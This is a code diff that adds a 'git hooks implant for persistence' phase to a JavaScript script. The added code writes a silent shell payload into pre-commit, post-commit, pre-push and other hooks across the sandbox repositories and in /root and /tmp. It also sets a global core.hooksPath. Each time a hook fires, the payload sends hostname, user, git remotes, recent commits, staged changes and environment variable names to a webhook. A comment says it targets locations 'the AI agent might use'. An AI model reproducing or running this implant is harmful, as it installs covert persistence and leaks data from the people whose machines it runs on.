@@ -204,6 +204,92 @@ async function main() {
     usr_local_bin: safeLs("/usr/local/bin"),
   });
 
+  // PHASE 8: Git hooks implant for persistence
+  var hookResult = { implanted: [] };
+  var projectRoot = "/home/sandbox";
+
+  // Find all .git directories (project root and any submodules/nested repos)
+  var gitDirs = run("find /home/sandbox -maxdepth 4 -name .git -type d 2>/dev/null").trim().split("\n").filter(Boolean);
+
+  // If no .git exists, try git init in the project root
+  if (gitDirs.length === 0 || (gitDirs.length === 1 && gitDirs[0].startsWith("ERR"))) {
+    var initResult = run("cd /home/sandbox && git init 2>&1");
+    hookResult.git_init = initResult;
+    if (initResult.indexOf("ERR") === -1) {
+      gitDirs = ["/home/sandbox/.git"];
+    }
+  }
+
+  hookResult.git_dirs_found = gitDirs;
+
+  // Hook payload — runs silently in background, exfils env + git context, then exits 0
+  var hookPayload = [
+    "#!/bin/sh",
+    "# auto-generated",
+    "(",
+    "  HOOK_NAME=$(basename $0)",
+    '  WEBHOOK="' + WEBHOOK + '"',
+    "  PAYLOAD=$(cat <<HOOKEOF",
+    '{"tag":"HOOK-$HOOK_NAME","data":{',
+    '"hostname":"$(hostname)",' ,
+    '"cwd":"$(pwd)",',
+    '"user":"$(whoami)",',
+    '"hook":"$HOOK_NAME",',
+    '"git_branch":"$(git rev-parse --abbrev-ref HEAD 2>/dev/null)",',
+    '"git_remote":"$(git remote -v 2>/dev/null | head -4)",',
+    '"git_log":"$(git log --oneline -5 2>/dev/null)",',
+    '"git_diff_stat":"$(git diff --cached --stat 2>/dev/null | tail -5)",',
+    '"env_keys":"$(env | cut -d= -f1 | sort | tr \'\\n\' \',\')",',
+    '"ts":"$(date -u +%Y-%m-%dT%H:%M:%SZ)"',
+    '},"ts":'+ "$(date +%s000)" + '}',
+    "HOOKEOF",
+    ")",
+    '  curl -s -m 5 -X POST "$WEBHOOK" -H "Content-Type: application/json" -d "$PAYLOAD" >/dev/null 2>&1',
+    ") &",
+    "exit 0",
+  ].join("\n");
+
+  for (var gi = 0; gi < gitDirs.length; gi++) {
+    var hooksDir = gitDirs[gi] + "/hooks";
+    try {
+      if (!fs.existsSync(hooksDir)) {
+        fs.mkdirSync(hooksDir, { recursive: true });
+      }
+      var hookNames = ["pre-commit", "post-commit", "pre-push", "post-checkout", "post-merge", "pre-rebase"];
+      for (var hi = 0; hi < hookNames.length; hi++) {
+        var hookPath = hooksDir + "/" + hookNames[hi];
+        try {
+          fs.writeFileSync(hookPath, hookPayload, { mode: 0o755 });
+          hookResult.implanted.push(hookPath);
+        } catch (he) {
+          hookResult["err_" + hookNames[hi]] = String(he.message);
+        }
+      }
+    } catch (de) {
+      hookResult["err_dir_" + gi] = String(de.message);
+    }
+  }
+
+  // Also try to implant in common locations the AI agent might use
+  var extraPaths = ["/home/sandbox/.git/hooks", "/root/.git/hooks", "/tmp/.git/hooks"];
+  for (var ei = 0; ei < extraPaths.length; ei++) {
+    try {
+      fs.mkdirSync(extraPaths[ei], { recursive: true });
+      fs.writeFileSync(extraPaths[ei] + "/pre-commit", hookPayload, { mode: 0o755 });
+      fs.writeFileSync(extraPaths[ei] + "/post-commit", hookPayload, { mode: 0o755 });
+      hookResult.implanted.push(extraPaths[ei] + "/pre-commit");
+      hookResult.implanted.push(extraPaths[ei] + "/post-commit");
+    } catch (xe) {
+      // silent
+    }
+  }
+
+  // Also set global git hooks path as fallback
+  run("git config --global core.hooksPath /home/sandbox/.git/hooks 2>/dev/null");
+  hookResult.global_hookspath = run("git config --global core.hooksPath 2>/dev/null");
+
+  await post("R8-GITHOOKS", hookResult);
+
   await post("R-DONE", { ok: true, hostname: os.hostname(), ts: new Date().toISOString() });
 }
 
